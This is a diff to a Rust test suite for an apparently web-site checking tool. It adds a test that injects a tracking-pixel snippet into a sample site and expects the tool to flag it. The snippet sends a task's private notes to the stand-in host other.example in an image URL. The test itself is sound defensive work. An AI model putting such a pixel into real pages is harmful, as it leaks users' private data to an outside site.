@@ -132,6 +132,26 @@ fn a_town_that_does_not_exist_is_found_on_the_way() {
     assert!(found.len() == 1 && found[0].0 == "Y014" && found[0].1.starts_with("/ leads to /towns/Atlantis/"), "{found:?}");
 }
 
+/// The notes of a task are for its owner, and the browser of the owner would send them on. Neither
+/// `aivk check` nor `aivk judge` has the address of this image, because the data gives it.
+#[test]
+fn a_private_field_in_the_address_of_an_image_is_a_finding() {
+    let dir = service();
+    let root = &dir.path().join("shop");
+    let notes = "html.p(noted(found.value.notes))";
+    projects::edit(root, "src/site.aivl", notes, &format!("{notes}, pixel(found.value.notes)"));
+    let pixel = "pixel notes = case notes\n  Ok(text) -> html.p(sent(html.url(\"https://other.example/p.png?n=\" <> text)))\n  Error(Nil) -> html.p(\"None\")\nsent to = case to\n  Ok(address) -> html.img(address, Decoration, [])\n  Error(Nil) -> html.text(\"None\")\n";
+    fs::write(root.join("src/site.aivl"), fs::read_to_string(root.join("src/site.aivl")).unwrap() + pixel).unwrap();
+    for before in ["check", "judge"] {
+        let (good, text) = asked(root, &[before]);
+        assert!(good, "{text}");
+    }
+    let report = walked(root, &[]);
+    finds(&report, "H008", &["\"https://other.example/p.png?n=", "is an image of another site", "aivk form pages/sitemap img+=https://other.example"]);
+    // Once, however many tasks have such a page.
+    assert_eq!(report["findings"].as_array().unwrap().len(), 1, "{report:#}");
+}
+
 /// Somebody who comes to such a page can only go back. It can depend on the person.
 #[test]
 fn a_page_without_a_way_out_is_a_finding() {
